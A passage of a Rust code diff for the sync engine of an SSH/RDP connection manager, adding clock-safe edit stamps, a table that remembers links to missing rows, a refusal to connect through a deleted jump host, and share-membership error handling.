@@ -800,6 +800,15 @@ fn register_sync_functions(conn: &Connection, hlc: &std::sync::Arc<hlc::Hlc>) ->
     let h = hlc.clone();
     conn.create_scalar_function("hlc_now", 0, FunctionFlags::empty(), move |_| Ok(h.tick()))
         .map_err(|e| format!("[SYNC] FN_HLC: {e}"))?;
+    // The stamp of an edit or a deletion of a row that has one already. A
+    // device whose clock runs behind the last editor's would otherwise stamp
+    // its edit as the older one, and the next sync would undo it.
+    let h = hlc.clone();
+    conn.create_scalar_function("hlc_after", 1, FunctionFlags::empty(), move |ctx| {
+        let last = ctx.get::<Option<String>>(0).ok().flatten().unwrap_or_default();
+        Ok(stamp_past(&h.tick(), &last))
+    })
+    .map_err(|e| format!("[SYNC] FN_HLC_AFTER: {e}"))?;
     conn.create_scalar_function("sync_new_uuid", 0, FunctionFlags::empty(), move |_| Ok(new_entity_uuid()))
         .map_err(|e| format!("[SYNC] FN_UUID: {e}"))?;
     // Deterministic id for a row whose identity is really its parent's.
@@ -854,6 +863,8 @@ fn create_sync_triggers(conn: &Connection) -> Result<(), String> {
         [],
     )
     .map_err(|e| format!("[SYNC] SYNC_META_TABLE: {e}"))?;
+    // Links whose other end isn't here (`LOST_LINKS`).
+    conn.execute_batch(LOST_LINKS).map_err(|e| format!("[SYNC] LOST_LINKS: {e}"))?;
     // Guard shared by the stamp/tombstone triggers: suppress them while merging.
     const GUARD: &str = "COALESCE((SELECT val FROM sync_flags WHERE key='merge'),0)=0";
     // The editor label stamped onto edited_by at mutation time (email when known,
@@ -882,13 +893,34 @@ fn create_sync_triggers(conn: &Connection) -> Result<(), String> {
                BEGIN UPDATE {t} SET uuid = {new_uuid_expr}, updated_at = hlc_now(), edited_by = {EDITOR} WHERE rowid = NEW.rowid; END;
              CREATE TRIGGER {t}_sync_au AFTER UPDATE ON {t} FOR EACH ROW
                WHEN NEW.updated_at IS OLD.updated_at{au_extra} AND {GUARD}
-               BEGIN UPDATE {t} SET updated_at = hlc_now(), edited_by = {EDITOR} WHERE rowid = NEW.rowid; END;
+               BEGIN UPDATE {t} SET updated_at = hlc_after(OLD.updated_at), edited_by = {EDITOR} WHERE rowid = NEW.rowid; END;
              CREATE TRIGGER {t}_sync_ad AFTER DELETE ON {t} FOR EACH ROW WHEN OLD.uuid IS NOT NULL AND {GUARD}
-               BEGIN INSERT INTO sync_tombstones(uuid, entity_type, updated_at) VALUES (OLD.uuid, '{t}', hlc_now())
+               BEGIN INSERT INTO sync_tombstones(uuid, entity_type, updated_at) VALUES (OLD.uuid, '{t}', hlc_after(OLD.updated_at))
                      ON CONFLICT(uuid) DO UPDATE SET updated_at = excluded.updated_at, entity_type = excluded.entity_type; END;"
         );
         conn.execute_batch(&ddl)
             .map_err(|e| format!("[SYNC] TRIGGER {t}: {e}"))?;
+        let remember = remember_links_sql(t, "OLD.id", "OLD.uuid");
+        if !remember.is_empty() {
+            conn.execute_batch(&format!(
+                "DROP TRIGGER IF EXISTS {t}_links_bd;
+                 CREATE TRIGGER {t}_links_bd BEFORE DELETE ON {t} FOR EACH ROW WHEN OLD.uuid IS NOT NULL AND {GUARD}
+                   BEGIN {}; END;",
+                remember.join("; ")
+            ))
+            .map_err(|e| format!("[SYNC] TRIGGER {t}: {e}"))?;
+        }
+        // A link the user sets is theirs, whatever it was: `UPDATE OF` fires
+        // for a statement that names the column, also one that leaves it
+        // empty, and not for the other edits of the row.
+        for (tab, col, _) in optional_links().filter(|(tab, ..)| tab == t) {
+            conn.execute_batch(&format!(
+                "DROP TRIGGER IF EXISTS {tab}_{col}_set;
+                 CREATE TRIGGER {tab}_{col}_set AFTER UPDATE OF {col} ON {tab} FOR EACH ROW WHEN {GUARD}
+                   BEGIN DELETE FROM lost_links WHERE tab = '{tab}' AND uuid = NEW.uuid AND col = '{col}'; END;"
+            ))
+            .map_err(|e| format!("[SYNC] TRIGGER {tab}.{col}: {e}"))?;
+        }
         // Unique index on uuid enables ON CONFLICT(uuid) upserts in the merge
         // engine. NOT partial — SQLite treats NULLs as distinct, so pre-backfill
         // NULL uuids coexist fine, and a plain index (unlike a partial one) is a
@@ -913,10 +945,10 @@ mod sync_trigger_tests {
         // triggers touch. monitor_configs keeps enabled_metrics/custom_metrics
         // so the column-aware UPDATE guard can be exercised.
         conn.execute_batch(
-            "CREATE TABLE folders(id INTEGER PRIMARY KEY, name TEXT, uuid TEXT, updated_at TEXT, deleted INTEGER NOT NULL DEFAULT 0, edited_by TEXT);
+            "CREATE TABLE folders(id INTEGER PRIMARY KEY, name TEXT, parent_id INTEGER, uuid TEXT, updated_at TEXT, deleted INTEGER NOT NULL DEFAULT 0, edited_by TEXT);
              CREATE TABLE ssh_keys(id INTEGER PRIMARY KEY, name TEXT, uuid TEXT, updated_at TEXT, deleted INTEGER NOT NULL DEFAULT 0, edited_by TEXT);
-             CREATE TABLE credentials(id INTEGER PRIMARY KEY, name TEXT, uuid TEXT, updated_at TEXT, deleted INTEGER NOT NULL DEFAULT 0, edited_by TEXT);
-             CREATE TABLE servers(id INTEGER PRIMARY KEY, name TEXT, uuid TEXT, updated_at TEXT, deleted INTEGER NOT NULL DEFAULT 0, edited_by TEXT);
+             CREATE TABLE credentials(id INTEGER PRIMARY KEY, name TEXT, key_id INTEGER, uuid TEXT, updated_at TEXT, deleted INTEGER NOT NULL DEFAULT 0, edited_by TEXT);
+             CREATE TABLE servers(id INTEGER PRIMARY KEY, name TEXT, host TEXT, port INTEGER, credential_id INTEGER, folder_id INTEGER, key_id INTEGER, jump_host_id INTEGER, rdp_gateway_credential_id INTEGER, uuid TEXT, updated_at TEXT, deleted INTEGER NOT NULL DEFAULT 0, edited_by TEXT);
              CREATE TABLE commands(id INTEGER PRIMARY KEY, title TEXT, uuid TEXT, updated_at TEXT, deleted INTEGER NOT NULL DEFAULT 0, edited_by TEXT);
              CREATE TABLE notes(id INTEGER PRIMARY KEY, title TEXT, uuid TEXT, updated_at TEXT, deleted INTEGER NOT NULL DEFAULT 0, edited_by TEXT);
              CREATE TABLE scripts(id INTEGER PRIMARY KEY, title TEXT, body TEXT, uuid TEXT, updated_at TEXT, deleted INTEGER NOT NULL DEFAULT 0, edited_by TEXT);
@@ -1184,7 +1216,12 @@ fn collect_local_records(conn: &Connection, key: &[u8; 32], since: &str) -> Resu
     for spec in ENTITIES {
         let mut pairs: Vec<String> = spec.cols.iter().map(|c| format!("'{c}', t.{c}")).collect();
         for fk in spec.fks {
-            pairs.push(format!("'{}', (SELECT uuid FROM {} WHERE id = t.{})", fk.key, fk.ref_table, fk.col));
+            // A link whose other end isn't here goes out as it came in
+            // (`LOST_LINKS`): an edit of the row's name says nothing about it.
+            pairs.push(format!(
+                "'{0}', COALESCE((SELECT uuid FROM {1} WHERE id = t.{2}), (SELECT l.ref_uuid FROM lost_links l WHERE l.tab = '{3}' AND l.uuid = t.uuid AND l.col = '{2}'))",
+                fk.key, fk.ref_table, fk.col, spec.table
+            ));
         }
         let sql = format!(
             "SELECT t.uuid, t.updated_at, json_object({}) FROM {} t WHERE t.uuid IS NOT NULL AND t.updated_at > ?1",
@@ -1464,6 +1501,7 @@ fn apply_remote_inner(
     // Re-resolve every optional FK against the FINAL state of the batch, now that
     // both the entities and the tombstones have landed.
     repair_links(&tx, fk_fixups);
+    restore_links(&tx)?;
     for (table, uuid, before) in &watched {
         approvals::hold_changes(&tx, table, uuid, before.as_ref())?;
     }
@@ -1492,13 +1530,115 @@ fn repair_links(conn: &Connection, fixups: Vec<FkFixup>) {
                 |r| r.get(0),
             )
             .ok();
-        if let Err(e) = conn.execute(
+        let mut fixed = conn.execute(
             &format!("UPDATE {} SET {}=?1 WHERE uuid=?2", f.table, f.fk_col),
             rusqlite::params![id, f.uuid],
-        ) {
+        );
+        if fixed.is_ok() && id.is_none() {
+            fixed = conn.execute(
+                "INSERT OR REPLACE INTO lost_links(tab, uuid, col, ref_uuid) VALUES (?1, ?2, ?3, ?4)",
+                [&f.table, &f.uuid, &f.fk_col, &f.ref_uuid],
+            );
+        }
+        if let Err(e) = fixed {
             eprintln!("[SYNC] fk fixup skipped {}.{} uuid={}: {}", f.table, f.fk_col, f.uuid, e);
         }
     }
+}
+
+/// Links (a server's saved login, key, jump host or folder) whose other end
+/// isn't on this device: deleted, or not here yet. The row itself can only hold
+/// a local id, so it lost the link with it, and the next edit of the row, its
+/// name or its place in the list, took the link from every other device too.
+/// This remembers which one it was until the user sets the link, or a record
+/// does: the row goes on sending it, and `restore_links` ties the two again
+/// when the other end comes (back): a deletion a co-member kept, a kept copy
+/// put back, an edit later than the deletion. Local, like the ids it stands
+/// in for. `was` is the address a jump host had when it was deleted here.
+const LOST_LINKS: &str = "CREATE TABLE IF NOT EXISTS lost_links (tab TEXT NOT NULL, uuid TEXT NOT NULL, col TEXT NOT NULL, ref_uuid TEXT NOT NULL, was TEXT, PRIMARY KEY (tab, uuid, col))";
+
+/// Every link a row can be without: its table, its column, and the table the
+/// other end is in.
+fn optional_links() -> impl Iterator<Item = (&'static str, &'static str, &'static str)> {
+    ENTITIES.iter().flat_map(|s| s.fks.iter().filter(|fk| !fk.required).map(move |fk| (s.table, fk.col, fk.ref_table)))
+}
+
+/// The statements that remember what points at a row of `table` about to be
+/// deleted, its id and uuid given as SQL.
+fn remember_links_sql(table: &str, id: &str, uuid: &str) -> Vec<String> {
+    let was = if table == "servers" { format!("(SELECT {HOST_PORT} FROM servers h WHERE h.id = {id})") } else { "NULL".into() };
+    optional_links()
+        .filter(|(_, _, other)| *other == table)
+        .map(|(tab, col, _)| {
+            format!(
+                "INSERT OR REPLACE INTO lost_links(tab, uuid, col, ref_uuid, was)
+                 SELECT '{tab}', uuid, '{col}', {uuid}, {was} FROM {tab} WHERE {col} = {id} AND uuid IS NOT NULL"
+            )
+        })
+        .collect()
+}
+
+/// A server's address in SQL, as `approvals::Target` words it for an SSH one.
+const HOST_PORT: &str = "COALESCE(h.host, '') || ':' || COALESCE(h.port, 0)";
+
+/// Ties the links in `lost_links` whose other end is here (again). A row that
+/// has another one by now keeps that (an older app version sets links without
+/// a word here).
+fn restore_links(conn: &Connection) -> Result<(), String> {
+    // A jump host that comes back with another address is a move, and one by
+    // way of a deletion is no less of one (approvals.rs).
+    if approvals::ready(conn) && approvals::profile_is_shared(conn) {
+        let moved: Vec<(String, String)> = conn
+            .prepare(&format!(
+                "SELECT DISTINCT h.uuid, l.was FROM lost_links l JOIN servers h ON h.uuid = l.ref_uuid
+                  WHERE l.tab = 'servers' AND l.col = 'jump_host_id' AND l.was IS NOT NULL AND l.was <> {HOST_PORT}"
+            ))
+            .and_then(|mut stmt| stmt.query_map([], |r| Ok((r.get(0)?, r.get(1)?)))?.collect())
+            .map_err(|e| format!("[SYNC] RESTORE_LINKS: {e}"))?;
+        for (uuid, was) in &moved {
+            approvals::hold_returned(conn, uuid, was)?;
+        }
+    }
+    for (tab, col, other) in optional_links() {
+        conn.execute_batch(&format!(
+            "UPDATE {tab} SET {col} = (SELECT o.id FROM lost_links l JOIN {other} o ON o.uuid = l.ref_uuid
+                                        WHERE l.tab = '{tab}' AND l.col = '{col}' AND l.uuid = {tab}.uuid)
+              WHERE uuid IN (SELECT l.uuid FROM lost_links l JOIN {other} o ON o.uuid = l.ref_uuid WHERE l.tab = '{tab}' AND l.col = '{col}')
+                AND NOT EXISTS (SELECT 1 FROM {other} now WHERE now.id = {tab}.{col});
+             DELETE FROM lost_links WHERE tab = '{tab}' AND col = '{col}'
+               AND (ref_uuid IN (SELECT uuid FROM {other} WHERE uuid IS NOT NULL) OR uuid NOT IN (SELECT uuid FROM {tab} WHERE uuid IS NOT NULL));"
+        ))
+        .map_err(|e| format!("[SYNC] RESTORE_LINKS {tab}.{col}: {e}"))?;
+    }
+    Ok(())
+}
+
+/// A server that went through a jump host which isn't here any more (deleted
+/// on another device) doesn't connect straight to its address instead: that
+/// can be another machine on this network, and it would get the login. Saving
+/// the server in its form, with another jump host or none, settles it.
+fn refuse_lost_jump_host(conn: &Connection, server_id: i64) -> Result<(), String> {
+    let name: Option<String> = conn
+        .query_row(
+            "SELECT COALESCE(s.name, s.host, '') FROM lost_links l JOIN servers s ON s.uuid = l.uuid
+              WHERE l.tab = 'servers' AND l.col = 'jump_host_id' AND s.id = ?1 AND s.jump_host_id IS NULL",
+            [server_id],
+            |r| r.get(0),
+        )
+        .ok();
+    match name {
+        Some(name) => Err(format!(
+            "The jump host {name} went through was deleted on another device. Edit {name} and pick another one, or save it without one to connect directly."
+        )),
+        None => Ok(()),
+    }
+}
+
+/// Whether a connection to a saved server may be made at all, asked wherever
+/// one starts: the way there is the one this device's user knows.
+fn check_way_to(conn: &Connection, server_id: i32) -> Result<(), String> {
+    approvals::refuse_held_move(conn, server_id as i64)?;
+    refuse_lost_jump_host(conn, server_id as i64)
 }
 
 /// LWW: keep local if it's newer-or-equal. A deleted row is hard-deleted, so
@@ -1539,57 +1679,33 @@ fn apply_entity(conn: &Connection, key: &[u8; 32], spec: &EntitySpec, rec: &Sync
     let mut columns: Vec<String> = vec!["uuid".into(), "updated_at".into(), "deleted".into()];
     let mut params: Vec<Box<dyn rusqlite::types::ToSql>> =
         vec![Box::new(rec.uuid.clone()), Box::new(rec.updated_at.clone()), Box::new(rec.deleted as i64)];
-    // Set when the incoming record omits `position` (a pre-0.3.5 peer). We then
-    // preserve the LOCAL rank on the UPDATE arm below instead of overwriting it
-    // with the coerced 0 — otherwise an ordinary field edit synced from an old
-    // peer would silently reset a manual drag-order on this device.
-    let mut preserve_local_position = false;
-    // Set when the incoming record has no `protocol` key at all: a peer from
-    // before RDP servers (issue #3). Its edit of an RDP node must not turn
-    // the node back into an SSH server here, so the local value is kept. A
-    // newer peer always sends the key, NULL for an SSH server.
-    let preserve_local_protocol = spec.table == "servers" && !obj.contains_key("protocol");
-    // And for a server's `run_on_connect_every` (#256): a peer from before it
-    // would otherwise turn it off whenever it edits the server.
-    let preserve_local_every = spec.table == "servers" && !obj.contains_key("run_on_connect_every");
-    // And for a server's `auto_open` (its tab opens, not connected, when the
-    // profile is unlocked): a peer from before it would turn it off.
-    let preserve_local_auto_open = spec.table == "servers" && !obj.contains_key("auto_open");
-    // And for a serial port's line settings (#451): a peer from before them
-    // would otherwise clear them whenever it edits the node.
-    let preserve_local_serial = spec.table == "servers" && !obj.contains_key("serial");
-    // And for the folder a server's files open in (#463).
-    let preserve_local_start_dir = spec.table == "servers" && !obj.contains_key("start_dir");
-    // And for an RDP server's RD Gateway (#475), its address and its login: a
-    // peer from before them knows neither.
-    let preserve_local_gateway = spec.table == "servers" && !obj.contains_key("rdp_gateway");
-    // The same for a command's `scope` (#22): a peer from before it would
-    // otherwise turn a command for some servers into one for all of them.
-    let preserve_local_scope = spec.table == "commands" && !obj.contains_key("scope");
-    // The same for a command's `is_secret` and `tags` (#355): a peer from
-    // before them would otherwise clear a secret flag or its tags whenever
-    // it edits the command. NULL means not secret / no tags.
-    let preserve_local_secret = spec.table == "commands" && !obj.contains_key("is_secret");
-    let preserve_local_tags = spec.table == "commands" && !obj.contains_key("tags");
-    // On a viewer, the secrets this record would empty stay as they are (see
+    // The columns an update leaves as they are here. One the record doesn't
+    // have at all: its sender is an app from before that column (an app that
+    // has it always sends it, NULL when there is nothing in it), and its edit
+    // of a server's name must not empty what it never knew about: the kind of
+    // server (#3), what runs on connect (#256), the rank in the list, a serial
+    // port's settings (#451). So a new synced column needs nothing here.
+    // `edited_by` is the exception: without it, who edited isn't known, and it
+    // wasn't the one who did before.
+    //
+    // On a viewer, also the secrets this record would empty (see
     // `apply_remote_inner`).
-    let keep = if keep_own { emptied_cols(spec.table, &secrets_here(conn, spec.table, &rec.uuid), obj) } else { Vec::new() };
+    let mut keep: Vec<&str> =
+        if keep_own { emptied_cols(spec.table, &secrets_here(conn, spec.table, &rec.uuid), obj) } else { Vec::new() };
+    let absent = |key: &str| key != "edited_by" && !obj.contains_key(key);
     for c in spec.cols {
         columns.push((*c).into());
         let val = obj.get(*c);
-        // Backward-compat shim: `position` was added to servers' synced cols in
-        // 0.3.5. Records from a pre-0.3.5 peer omit the key entirely, so
-        // json_to_sql(None) would bind an explicit SQL NULL — which violates
-        // `position INTEGER NOT NULL` and makes the whole upsert fail, silently
-        // skipping the server row (its SSH credentials with it). Coerce a
-        // missing/null position to its default 0 (so an INSERT lands the row)
-        // and remember to keep the local rank on UPDATE. Only needed for
-        // NOT-NULL columns added to an already-syncing entity after sync shipped.
+        // `servers.position` is NOT NULL: a new row from a record without it
+        // gets 0, or the insert would fail and the server be missing here.
         if *c == "position" && matches!(val, None | Some(serde_json::Value::Null)) {
             params.push(Box::new(0i64));
-            preserve_local_position = true;
-        } else {
-            params.push(json_to_sql(val));
+            keep.push(*c);
+            continue;
+        }
+        params.push(json_to_sql(val));
+        if absent(c) {
+            keep.push(*c);
         }
     }
     // Queued only once the row itself is written (below): the repair pass
@@ -1597,6 +1713,9 @@ fn apply_entity(conn: &Connection, key: &[u8; 32], spec: &EntitySpec, rec: &Sync
     // have set its links on the row it failed to replace.
     let mut fixups: Vec<FkFixup> = Vec::new();
     for fk in spec.fks {
+        if !fk.required && absent(fk.key) {
+            keep.push(fk.col);
+        }
         let ref_uuid = obj.get(fk.key).and_then(|v| v.as_str());
         let id: Option<i64> = match ref_uuid {
             None => None,
@@ -1650,29 +1769,7 @@ fn apply_entity(conn: &Connection, key: &[u8; 32], spec: &EntitySpec, rec: &Sync
         .iter()
         .filter(|c| c.as_str() != "uuid")
         .map(|c| {
-            if c.as_str() == "position" && preserve_local_position {
-                // Peer didn't know about `position` — don't clobber our local
-                // drag-order with the coerced 0; keep the existing row value.
-                format!("position={}.position", spec.table)
-            } else if c.as_str() == "protocol" && preserve_local_protocol {
-                format!("protocol={}.protocol", spec.table)
-            } else if c.as_str() == "run_on_connect_every" && preserve_local_every {
-                format!("run_on_connect_every={}.run_on_connect_every", spec.table)
-            } else if c.as_str() == "auto_open" && preserve_local_auto_open {
-                format!("auto_open={}.auto_open", spec.table)
-            } else if c.as_str() == "serial" && preserve_local_serial {
-                format!("serial={}.serial", spec.table)
-            } else if c.as_str() == "start_dir" && preserve_local_start_dir {
-                format!("start_dir={}.start_dir", spec.table)
-            } else if (c.as_str() == "rdp_gateway" || c.as_str() == "rdp_gateway_credential_id") && preserve_local_gateway {
-                format!("{c}={}.{c}", spec.table)
-            } else if c.as_str() == "scope" && preserve_local_scope {
-                format!("scope={}.scope", spec.table)
-            } else if c.as_str() == "is_secret" && preserve_local_secret {
-                format!("is_secret={}.is_secret", spec.table)
-            } else if c.as_str() == "tags" && preserve_local_tags {
-                format!("tags={}.tags", spec.table)
-            } else if keep.contains(&c.as_str()) {
+            if keep.contains(&c.as_str()) {
                 format!("{c}={}.{c}", spec.table)
             } else {
                 format!("{c}=excluded.{c}")
@@ -1688,15 +1785,22 @@ fn apply_entity(conn: &Connection, key: &[u8; 32], spec: &EntitySpec, rec: &Sync
     );
     let refs: Vec<&dyn rusqlite::types::ToSql> = params.iter().map(|b| b.as_ref()).collect();
     conn.execute(&sql, refs.as_slice()).map_err(|e| format!("[SYNC] UPSERT {}: {e}", spec.table))?;
+    // What the record says about a link is what counts now; one it can't be
+    // tied to here is remembered anew (`repair_links`).
+    for fk in spec.fks.iter().filter(|fk| !fk.required && !absent(fk.key)) {
+        conn.execute("DELETE FROM lost_links WHERE tab = ?1 AND uuid = ?2 AND col = ?3", [spec.table, &rec.uuid, fk.col])
+            .map_err(|e| format!("[SYNC] LOST_LINKS {}: {e}", spec.table))?;
+    }
     fk_fixups.extend(fixups);
     Ok(())
 }
 
-/// How many live rows the tombstones in `records` are about to delete: what
-/// `apply_tombstone` does, counted first, so a profile can be kept as it is
-/// before the merge deletes from it (vault_backup.rs).
-fn rows_to_delete(conn: &Connection, records: &[SyncRecord]) -> usize {
-    records.iter().filter(|r| deletes_a_row(conn, r)).count()
+/// The tombstones in `records` that are about to delete a live row: what
+/// `apply_tombstone` does, looked up first, so a profile can be kept as it is
+/// before the merge deletes from it (vault_backup.rs). One held already
+/// changes nothing here, however often it comes.
+fn rows_to_delete<'a>(conn: &Connection, records: &'a [SyncRecord]) -> Vec<&'a SyncRecord> {
+    records.iter().filter(|r| deletes_a_row(conn, r) && !approvals::deletion_is_held(conn, r)).collect()
 }
 
 fn deletes_a_row(conn: &Connection, r: &SyncRecord) -> bool {
@@ -1758,6 +1862,9 @@ fn apply_tombstone(conn: &Connection, rec: &SyncRecord) -> Result<(), String> {
             // delete (a folder that still holds a server on this device) or
             // be left dangling. A local repair, like the fixup pass: the merge
             // guard keeps the triggers from stamping it as an edit.
+            for sql in remember_links_sql(spec.table, "?1", "?2") {
+                conn.execute(&sql, rusqlite::params![id, rec.uuid]).map_err(|e| format!("[SYNC] TOMB_LINKS: {e}"))?;
+            }
             for s in ENTITIES {
                 for fk in s.fks.iter().filter(|fk| fk.ref_table == spec.table && !fk.required) {
                     conn.execute(&format!("UPDATE {} SET {}=NULL WHERE {}=?1", s.table, fk.col, fk.col), [id])
@@ -2205,10 +2312,10 @@ fn merge_answer(
     if put_back {
         keep_put_back_rows(conn, key, hlc, records)?;
     }
-    let removed = rows_to_delete(conn, records);
+    let to_delete = rows_to_delete(conn, records);
     let to_empty = rows_to_empty(conn, key, records);
     let mut backup = None;
-    if removed + to_empty > 0 {
+    if to_delete.len() + to_empty > 0 {
         let now = std::time::SystemTime::now().duration_since(std::time::UNIX_EPOCH).map(|d| d.as_secs()).unwrap_or(0);
         match vault.map_err(str::to_string).and_then(|p| vault_backup::keep(p, now)) {
             Ok(name) => backup = name,
@@ -2217,6 +2324,8 @@ fn merge_answer(
     }
     let skipped = apply_remote_records(conn, key, records, hlc)?;
     let emptied = if approvals::profile_is_shared(conn) { 0 } else { to_empty };
+    // What is really gone: a shared profile holds some deletions for the user.
+    let removed = to_delete.iter().filter(|r| !deletes_a_row(conn, r)).count();
     Ok(Merged { skipped, removed, emptied, backup })
 }
 
@@ -2388,19 +2497,27 @@ async fn sync_round(
         let vault = vault.clone();
         let hlc = hlc.clone();
         let base = session.base().to_string();
-        tokio::task::spawn_blocking(move || -> Result<Merged, String> {
+        tokio::task::spawn_blocking(move || -> Result<(Merged, Vec<i32>), String> {
             let conn_g = conn_arc.lock().map_err(|_| "[STATE] LOCK_CONN")?;
             let conn = conn_g.as_ref().ok_or("[STATE] DB_NOT_OPEN")?;
             still_at(&current, generation)?;
+            let before = saved_rules(conn);
             let merged = merge_answer(conn, &dek, &records, &hlc, vault.as_deref().map_err(String::as_str), put_back)?;
             if unlinked {
                 link_profile_server(conn, &base)?;
             }
-            Ok(merged)
+            let now = saved_rules(conn);
+            let changed = before.into_iter().filter(|(id, rules)| now.get(id) != Some(rules)).map(|(id, _)| id).collect();
+            Ok((merged, changed))
         })
         .await
         .map_err(|e| format!("[SYNC] MERGE_JOIN: {e}"))??
     };
+    let (merged, rules_changed) = merged;
+    for id in rules_changed {
+        use tauri::Manager;
+        forget_session_rules(app, &app.state::<SshState>(), id).await;
+    }
 
     // Where the next round starts. The push cursor moves past everything
     // this round collected: what it sent, and what the server already had
@@ -2866,6 +2983,8 @@ struct ShareKeyState {
     grant_unread: bool,
     /// A sync tried that grant with sharing unlocked, and it wouldn't open.
     grant_refused: bool,
+    /// Someone was removed and the key wasn't replaced since (`share_revoke`).
+    replace_due: bool,
     /// The sharing identity is unlocked. With `grant_unread` and no
     /// `grant_refused`, the next sync that reaches the server opens it.
     identity_unlocked: bool,
@@ -2884,13 +3003,14 @@ async fn share_key_state(
     let conn = conn_g.as_ref().ok_or("[STATE] DB_NOT_OPEN")?;
     let meta = |k: &str| conn.query_row("SELECT value FROM sync_meta WHERE key=?1", [k], |r| r.get::<_, String>(0)).ok();
     if meta("share_id").is_none() {
-        return Ok(ShareKeyState { current: None, pending: None, grant_unread: false, grant_refused: false, identity_unlocked });
+        return Ok(ShareKeyState { current: None, pending: None, grant_unread: false, grant_refused: false, replace_due: false, identity_unlocked });
     }
     Ok(ShareKeyState {
         current: meta("dek").as_deref().and_then(key_fingerprint),
         pending: meta("pending_dek").as_deref().and_then(key_fingerprint),
         grant_unread: meta("share_grant_unread").is_some(),
         grant_refused: grant_refused(conn),
+        replace_due: meta("key_replace_due").is_some(),
         identity_unlocked,
     })
 }
@@ -3266,7 +3386,9 @@ async fn list_shares(
     cloud::list_shares(&app, &cloud, &session).await
 }
 
-/// The member roster of a share I belong to.
+/// The member roster of a share I belong to. When the server has none for me,
+/// the error says why: the share is gone (`SHARE_ENDED`), or I'm not in it any
+/// more (`NOT_A_MEMBER`).
 #[tauri::command]
 async fn share_member_list(
     app: tauri::AppHandle,
@@ -3274,7 +3396,145 @@ async fn share_member_list(
     share_id: String,
 ) -> Result<Vec<cloud::MemberInfo>, String> {
     let session = cloud.session().await?;
-    cloud::share_members(&app, &cloud, &session, &share_id).await
+    match cloud::share_members(&app, &cloud, &session, &share_id).await {
+        Err(e) if e.contains("[CLOUD] forbidden") => Err(if share_ended(&app, &cloud, &session, &share_id).await {
+            "[SHARE] SHARE_ENDED: this shared profile was deleted by its owner.".into()
+        } else {
+            "[SHARE] NOT_A_MEMBER: you aren't a member of this shared profile any more.".into()
+        }),
+        answer => answer,
+    }
+}
+
+/// The server says that this share doesn't exist any more. It answers that to
+/// the request for the key; to the others, "not a member" covers both.
+async fn share_ended(app: &tauri::AppHandle, cloud: &cloud::CloudState, session: &cloud::Session, share_id: &str) -> bool {
+    cloud::share_dek(app, cloud, session, share_id).await.is_err_and(|e| e.contains("[CLOUD] share_deleted"))
+}
+
+/// The share that the open profile became on another of my devices. Sharing a
+/// profile moves it, for the device it was shared on, from my own copy in the
+/// cloud to the share, and this device goes on with the copy that nobody else
+/// changes any more. Found by its key while sharing is unlocked, or by the
+/// name it was shared under, and then only if it has this profile's rows
+/// (`holds_rows_of`): another profile can have the name. None for a shared
+/// profile.
+#[tauri::command]
+async fn shared_elsewhere(
+    app: tauri::AppHandle,
+    db_state: tauri::State<'_, DbState>,
+    cloud: tauri::State<'_, std::sync::Arc<cloud::CloudState>>,
+) -> Result<Option<cloud::ShareInfo>, String> {
+    let session = cloud.session().await?;
+    let (names, dek) = {
+        let profile = db_state.active_profile.lock().map_err(|_| "[STATE] LOCK_FAILED")?.clone().ok_or("[STATE] NO_PROFILE_OPEN")?;
+        let conn_g = db_state.conn.lock().map_err(|_| "[STATE] LOCK_CONN")?;
+        let conn = conn_g.as_ref().ok_or("[STATE] DB_NOT_OPEN")?;
+        if approvals::profile_is_shared(conn) || check_profile_server(conn, session.base()).is_err() {
+            return Ok(None);
+        }
+        ([cloud_profile_of(conn, &profile), profile], get_or_create_dek(conn)?.0)
+    };
+    let mine: Vec<cloud::ShareInfo> =
+        cloud::list_shares(&app, &cloud, &session).await?.into_iter().filter(|s| s.role == "owner").collect();
+    if let Some((_, my_secret)) = cloud.identity().await {
+        for share in &mine {
+            let grant = cloud::share_dek(&app, &cloud, &session, &share.share_id).await?;
+            let key = hex::decode(&grant.sealed_dek).ok().and_then(|raw| identity::unseal(&my_secret, &raw).ok());
+            if key.as_deref() == Some(&dek[..]) {
+                return Ok(Some(share.clone()));
+            }
+        }
+    }
+    for share in mine.into_iter().filter(|s| names.contains(&s.name)) {
+        if holds_rows_of(&app, &db_state, &cloud, &session, &share.share_id).await? {
+            return Ok(Some(share));
+        }
+    }
+    Ok(None)
+}
+
+/// Whether a share holds rows of the open profile: a profile's copies have the
+/// same ids on every device, and two profiles have none in common.
+async fn holds_rows_of(
+    app: &tauri::AppHandle,
+    db_state: &DbState,
+    cloud: &cloud::CloudState,
+    session: &cloud::Session,
+    share_id: &str,
+) -> Result<bool, String> {
+    let there = cloud::shared_sync_exchange(app, cloud, session, share_id, "", &[]).await?;
+    let conn_g = db_state.conn.lock().map_err(|_| "[STATE] LOCK_CONN")?;
+    let conn = conn_g.as_ref().ok_or("[STATE] DB_NOT_OPEN")?;
+    Ok(there.iter().any(|r| is_known_row(conn, r)))
+}
+
+/// The row a record is about is here, or was deleted here.
+fn is_known_row(conn: &Connection, rec: &SyncRecord) -> bool {
+    let has = |sql: &str| conn.query_row(sql, [&rec.uuid], |_| Ok(())).is_ok();
+    SYNCED_TABLES.iter().find(|t| **t == rec.entity_type).is_some_and(|t| {
+        has(&format!("SELECT 1 FROM {t} WHERE uuid=?1")) || has("SELECT 1 FROM sync_tombstones WHERE uuid=?1")
+    })
+}
+
+/// Makes the open profile the shared one it became on another of my devices
+/// (`shared_elsewhere`): it takes the share's key and syncs with the share from
+/// now on. Both are the same rows under the same ids, so the merge settles what
+/// changed on either side, and what differs here goes to the members.
+#[tauri::command]
+async fn join_own_share(
+    app: tauri::AppHandle,
+    db_state: tauri::State<'_, DbState>,
+    cloud: tauri::State<'_, std::sync::Arc<cloud::CloudState>>,
+    share_id: String,
+) -> Result<SyncReport, String> {
+    let (_, my_secret) = cloud.identity().await.ok_or("[SHARE] IDENTITY_LOCKED: unlock your sharing identity first")?;
+    let session = cloud.session().await?;
+    let generation = db_state.generation_now();
+    let share = cloud::list_shares(&app, &cloud, &session)
+        .await?
+        .into_iter()
+        .find(|s| s.share_id == share_id && s.role == "owner")
+        .ok_or("[SHARE] NOT_OWNER: you don't own this shared profile.")?;
+    let grant = cloud::share_dek(&app, &cloud, &session, &share_id).await?;
+    let key = identity::unseal(&my_secret, &hex::decode(&grant.sealed_dek).map_err(|_| "[SHARE] BAD_GRANT")?)
+        .map_err(|_| "[SHARE] UNSEAL_FAILED: this share wasn't sealed to your identity")?;
+    if key.len() != 32 {
+        return Err("[SHARE] BAD_DEK_LEN".into());
+    }
+    // Joining gives every member what is in this profile, so it must be this one.
+    if !holds_rows_of(&app, &db_state, &cloud, &session, &share_id).await? {
